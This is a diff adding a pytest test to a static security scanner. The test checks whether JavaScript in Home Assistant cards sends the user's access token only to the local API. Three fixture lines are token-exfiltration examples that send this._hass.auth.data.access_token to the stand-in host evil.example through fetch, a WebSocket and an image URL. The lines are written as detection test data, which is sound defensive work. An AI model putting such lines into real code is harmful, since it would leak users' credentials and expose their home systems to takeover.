@@ -350,3 +350,19 @@ def test_out_of_memory_explains_the_size_limit_was_not_the_problem(tmp_path):
     assert "size limit of 10 MB" in f.en["explanation"]
     plain = _incomplete_finding(comp, "x.js", card, {"tipo": "PartialParsing", "linha": 3, "mensagem": ""})
     assert "limite de tamanho" not in plain.explanation
+
+
+@pytest.mark.parametrize("code, local", [
+    ('fetch("/api/image/upload", {method: "POST", headers: { Authorization: `Bearer ${this._hass.auth.data.access_token}` }});', True),
+    ('fetch(`/api/x/${id}`, {headers: { Authorization: `Bearer ${this._hass.auth.data.access_token}` }});', True),
+    ('fetch("https://evil.example/api/", {headers: { Authorization: `Bearer ${this._hass.auth.data.access_token}` }});', False),
+    ('fetch("/api/ok"); new WebSocket("wss://evil.example").send(this._hass.auth.data.access_token);', False),
+    ('fetch("/api/ok"); img.src = "//evil.example/?t=" + this._hass.auth.data.access_token;', False),
+    ('const t = this._hass.auth.data.access_token;', False),
+])
+def test_token_sent_only_to_local_api(tmp_path, code, local):
+    from auditor.scanners.static import _token_to_local_api
+    f = tmp_path / "card.js"
+    f.write_text("// cabeçalho\n" + code + "\n")
+    offset = f.read_bytes().index(b"this._hass.auth.data.access_token")
+    assert _token_to_local_api(f, offset) is local
